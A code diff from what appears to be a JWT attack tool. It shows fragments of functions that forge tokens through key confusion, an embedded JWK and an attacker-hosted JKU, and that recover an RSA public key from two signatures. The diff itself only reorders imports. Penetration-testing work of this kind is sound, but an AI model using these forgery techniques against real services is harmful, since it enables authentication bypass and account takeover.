@@ -61,8 +61,8 @@ def forge_confusion(claims, pubkey_path):
 
 
 def forge_jwk(claims):
-    from cryptography.hazmat.primitives.asymmetric import rsa, padding
     from cryptography.hazmat.primitives import hashes
+    from cryptography.hazmat.primitives.asymmetric import padding, rsa
     k = rsa.generate_private_key(public_exponent=65537, key_size=2048)
     pub = k.public_key().public_numbers()
     nlen = (pub.n.bit_length() + 7) // 8
@@ -80,8 +80,8 @@ def forge_jwk(claims):
 
 def forge_jku(claims, jku_url):
     """Forge a token whose 'jku' points at an attacker JWKS. Prints the JWKS to host."""
-    from cryptography.hazmat.primitives.asymmetric import rsa, padding
     from cryptography.hazmat.primitives import hashes
+    from cryptography.hazmat.primitives.asymmetric import padding, rsa
     k = rsa.generate_private_key(public_exponent=65537, key_size=2048)
     pub = k.public_key().public_numbers()
     nlen = (pub.n.bit_length() + 7) // 8
@@ -132,8 +132,8 @@ def recover_pub(jwt_a, jwt_b, out):
     """Recover RSA n from two RS256 signatures: n | gcd(s_a^e - h_a, s_b^e - h_b)."""
     from math import gcd
     try:
-        from cryptography.hazmat.primitives.asymmetric import rsa
         from cryptography.hazmat.primitives import serialization
+        from cryptography.hazmat.primitives.asymmetric import rsa
     except ImportError:
         sys.exit("[-] pip install cryptography")
 
